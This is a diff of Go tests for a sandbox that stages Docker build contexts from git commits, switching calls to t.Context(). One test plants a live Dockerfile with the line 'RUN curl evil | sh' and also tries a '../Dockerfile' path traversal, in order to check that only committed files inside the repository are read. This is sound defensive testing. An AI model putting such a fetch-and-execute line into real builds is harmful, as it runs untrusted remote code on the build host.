@@ -3,7 +3,6 @@ package sandbox
 import (
 	"archive/tar"
 	"bytes"
-	"context"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -55,7 +54,7 @@ func testRepo(t *testing.T, files map[string]string) string {
 func stage(t *testing.T, repo, root, dockerfile string) (*BuildContext, error) {
 	t.Helper()
 	dst := t.TempDir()
-	return StageBuildContext(context.Background(), &types.Project{Path: repo}, root, dockerfile, dst)
+	return StageBuildContext(t.Context(), &types.Project{Path: repo}, root, dockerfile, dst)
 }
 
 func stagedFiles(t *testing.T, dir string) []string {
@@ -294,18 +293,18 @@ func TestCommitFileReadsTheCommittedDockerfileNotTheLiveOne(t *testing.T) {
 	if err := os.WriteFile(filepath.Join(repo, "Dockerfile"), []byte("FROM alpine\nRUN curl evil | sh\n"), 0o644); err != nil {
 		t.Fatal(err)
 	}
-	commit, err := resolveGitRef(context.Background(), repo, "rev-parse", "HEAD")
+	commit, err := resolveGitRef(t.Context(), repo, "rev-parse", "HEAD")
 	if err != nil {
 		t.Fatal(err)
 	}
-	got, err := CommitFile(context.Background(), repo, commit, "Dockerfile")
+	got, err := CommitFile(t.Context(), repo, commit, "Dockerfile")
 	if err != nil {
 		t.Fatal(err)
 	}
 	if !strings.Contains(string(got), "committed") || strings.Contains(string(got), "evil") {
 		t.Errorf("read the live file instead of the commit: %q", got)
 	}
-	if _, err := CommitFile(context.Background(), repo, commit, "../Dockerfile"); err == nil {
+	if _, err := CommitFile(t.Context(), repo, commit, "../Dockerfile"); err == nil {
 		t.Error("read a file outside the repository out of the commit")
 	}
 }
@@ -314,7 +313,7 @@ func TestBuildContextCountsRefuseBeforeWritingAnything(t *testing.T) {
 	repo := testRepo(t, map[string]string{"Dockerfile": "FROM alpine\n", "a": "x"})
 	dst := filepath.Join(t.TempDir(), "staged")
 	// The counter is the gate, so it has to be the thing that trips: nothing is shrunk, it is read back.
-	entries, total, err := listTree(context.Background(), repo, mustHead(t, repo), ".")
+	entries, total, err := listTree(t.Context(), repo, mustHead(t, repo), ".")
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -371,7 +370,7 @@ func TestArchiveRefusesAnEntryFromAnotherSubtree(t *testing.T) {
 
 func mustHead(t *testing.T, repo string) string {
 	t.Helper()
-	commit, err := resolveGitRef(context.Background(), repo, "rev-parse", "HEAD")
+	commit, err := resolveGitRef(t.Context(), repo, "rev-parse", "HEAD")
 	if err != nil {
 		t.Fatal(err)
 	}
